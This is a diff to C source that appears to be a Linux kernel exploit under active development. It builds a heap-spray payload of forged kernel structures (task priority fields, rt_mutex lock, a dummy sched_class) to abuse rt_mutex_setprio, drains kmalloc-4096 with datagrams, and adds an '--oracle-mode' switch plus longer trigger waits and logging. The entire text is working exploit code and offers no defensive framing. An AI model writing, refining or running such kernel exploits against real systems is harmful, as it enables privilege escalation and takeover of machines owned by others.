@@ -62,6 +62,7 @@ static int g_do_peek = 0;
 static int g_drain_recheck = 0;
 static int g_marker = 0;
 static int g_oracle = 0;
+static int g_oracle_mode = 0;  /* 1: phprio=0 (skip setprio) 2: setprio early-exit */
 static int g_hold = 0;
 static int g_leak_cpu_set = 0;
 static int g_prefill = 1024;   /* pre-wave1 dgrams to drain kmalloc-4096 */
@@ -524,6 +525,8 @@ static void s3_build_payload(uint8_t *pg, uint64_t S) {
 #define S3O_OLDCLS_OFF  0xC00u  /* dummy old sched_class; [old+0x90]==0 */
 
 static void s3o_build_payload(uint8_t *pg, uint64_t S) {
+    uint32_t phprio = S3O_PHPRIO;
+    if (g_oracle_mode == 1) phprio = 0;  /* top stays ph -> no setprio */
     memset(pg, 0, SPRAY_LEN);
     *(uint64_t *)(pg + RC_MAGIC_OFF) = RC_MAGIC_VAL;
     *(uint64_t *)(pg + RC_MAGIC_OFF + 8) = S;
@@ -542,9 +545,14 @@ static void s3o_build_payload(uint8_t *pg, uint64_t S) {
     *(uint64_t *)(pg + S3O_OWNER_OFF + X27_TASK_PI_BLOCKED_ON_OFF) = 0;
     /* A = S+0x600: A->prio (A+0xa0) = 50 */
     *(uint32_t *)(pg + S3O_A_OFF + X27_TASK_PRIO_OFF) = S3O_APRIO;
+    if (g_oracle_mode == 2) {
+        /* make rt_mutex_setprio early-return (pi_top_task==A && prio==min) */
+        *(uint32_t *)(pg + S3O_OWNER_OFF + X27_TASK_PRIO_OFF) = S3O_APRIO;
+        *(uint64_t *)(pg + S3O_OWNER_OFF + X27_TASK_PI_TOP_TASK_OFF) = S + S3O_A_OFF;
+    }
     /* old sched_class dummy: [S+0xC00+0x90] == 0 (memset) */
     /* oracle lock: owner = P = S, ph->prio = 200 */
-    s3_put_lock(pg, S, S3O_OLOCK_OFF, S + S3O_OWNER_OFF, S3O_PHPRIO);
+    s3_put_lock(pg, S, S3O_OLOCK_OFF, S + S3O_OWNER_OFF, phprio);
     /* ph->pi_tree_entry.__rb_parent_color = &ph->pi_tree_entry (RB_CLEAR_NODE):
      * chain +0x828 dequeue_prerequeue_top then skips rb_erase_cached. */
     uint64_t ph = S + S3O_OLOCK_OFF + S3O_PH_OFF;
@@ -788,7 +796,8 @@ static int stage3_oracle(uint64_t S) {
     g_s3_wait_ret = g_s3_wait_errno = 0;
     g_s3_t_tid = -1;
     pin_cpu(1);
-    printf("[s3o] oracle: S=%#llx P=%#llx A=%#llx lock=%#llx ph=%#llx pc=%#llx oldcls=%#llx\n",
+    printf("[s3o] oracle(mode=%d): S=%#llx P=%#llx A=%#llx lock=%#llx ph=%#llx pc=%#llx oldcls=%#llx\n",
+           g_oracle_mode,
            (unsigned long long)S, (unsigned long long)(S + S3O_OWNER_OFF),
            (unsigned long long)(S + S3O_A_OFF),
            (unsigned long long)(S + S3O_OLOCK_OFF),
@@ -837,8 +846,15 @@ static int stage3_oracle(uint64_t S) {
         free(buf);
         return 4;
     }
-    for (int i = 0; i < 1000 && !__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE); i++)
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE); i++) {
         usleep(1000);
+        if ((i % 500) == 499) {
+            printf("[s3o] hb waiting trigger i=%d done=%d t=%llums\n", i,
+                   __atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE),
+                   (unsigned long long)(now_ms() - g_t0));
+            fflush(stdout);
+        }
+    }
     printf("[s3o] trigger done=%d ret=%d errno=%d t=%llums\n",
            __atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE), g_s3_trig_ret,
            g_s3_trig_errno, (unsigned long long)(now_ms() - g_t0));
@@ -1085,6 +1101,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--drain-recheck")) g_drain_recheck = 1;
         else if (!strcmp(argv[i], "--marker")) g_marker = 1;
         else if (!strcmp(argv[i], "--oracle")) g_oracle = 1;
+        else if (!strcmp(argv[i], "--oracle-mode") && i + 1 < argc) g_oracle_mode = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--prefill") && i + 1 < argc) g_prefill = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--topup") && i + 1 < argc) g_topup = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hold")) g_hold = 1;
